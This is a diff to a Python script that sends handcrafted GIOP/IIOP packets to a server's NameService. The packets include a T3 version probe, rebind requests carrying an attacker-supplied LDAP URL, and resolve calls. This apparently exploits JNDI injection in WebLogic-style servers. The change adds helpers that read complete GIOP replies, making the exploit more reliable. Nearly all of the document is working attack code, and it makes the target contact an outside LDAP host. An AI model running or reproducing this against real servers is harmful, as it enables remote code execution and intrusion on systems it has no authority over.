@@ -126,6 +126,25 @@ expected_listen_port = int(sys.argv[3])
 ldap = sys.argv[4]
 timeout = 8
 
+def recv_exact(sock, count):
+    chunks = []
+    remaining = count
+    while remaining > 0:
+        chunk = sock.recv(remaining)
+        if not chunk:
+            raise RuntimeError("socket closed after %d of %d bytes" % (count - remaining, count))
+        chunks.append(chunk)
+        remaining -= len(chunk)
+    return b"".join(chunks)
+
+def recv_giop(sock):
+    header = recv_exact(sock, 12)
+    if header[:4] != b"GIOP":
+        raise RuntimeError("unexpected protocol header: %r" % header)
+    byteorder = "little" if (header[6] & 1) else "big"
+    body_len = int.from_bytes(header[8:12], byteorder)
+    return header + recv_exact(sock, body_len)
+
 def get_version(host, target_port):
     probe = bytes.fromhex(
         "743320392e322e302e300a41533a3235350a484c3a39320a4d5"
@@ -178,7 +197,7 @@ def send_probe():
     try:
         sock.connect((target, port))
         sock.send(bytes.fromhex("47494f50010200030000001700000002000000000000000b4e616d6553657276696365"))
-        buf = sock.recv(1024)
+        buf = recv_giop(sock)
         print("version=%s locate_response=%d" % (version, len(buf)), flush=True)
 
         ioff = 0x60
@@ -210,7 +229,7 @@ def send_probe():
             ldap_hex)
         request3_size = hex(len(request3) // 2)[2:].rjust(8, "0")
         sock.send(bytes.fromhex("47494f5001020000" + request3_size + request3))
-        buf = sock.recv(1024)
+        buf = recv_giop(sock)
         print("rebind1_response=%d" % len(buf), flush=True)
 
         startoff = 0x64 + lt + 0xc0 + len(target) + 0xac + lt + 0x5d
@@ -230,11 +249,11 @@ def send_probe():
             ldap_hex)
         request4_size = hex(len(request4) // 2)[2:].rjust(8, "0")
         sock.send(bytes.fromhex("47494f5001020000" + request4_size + request4))
-        buf = sock.recv(1024)
+        buf = recv_giop(sock)
         print("rebind2_response=%d" % len(buf), flush=True)
 
         sock.send(bytes.fromhex("47494f50010200030000001700000005000000000000000b4e616d6553657276696365"))
-        buf = sock.recv(1024)
+        buf = recv_giop(sock)
         print("locate2_response=%d" % len(buf), flush=True)
 
         request6 = (
@@ -243,7 +262,7 @@ def send_probe():
             key2 +
             "000000004245410000000004000a030100000000000000010000000574657374000000000000000100")
         sock.send(bytes.fromhex(request6))
-        buf = sock.recv(1024)
+        buf = recv_giop(sock)
         print("resolve1_response=%d" % len(buf), flush=True)
 
         request7 = (
@@ -252,7 +271,7 @@ def send_probe():
             key2 +
             "000000004245410000000004000a030100000000000000010000000574657374000000000000000100")
         sock.send(bytes.fromhex(request7))
-        buf = sock.recv(1024)
+        buf = recv_giop(sock)
         print("resolve2_response=%d" % len(buf), flush=True)
     finally:
         sock.close()
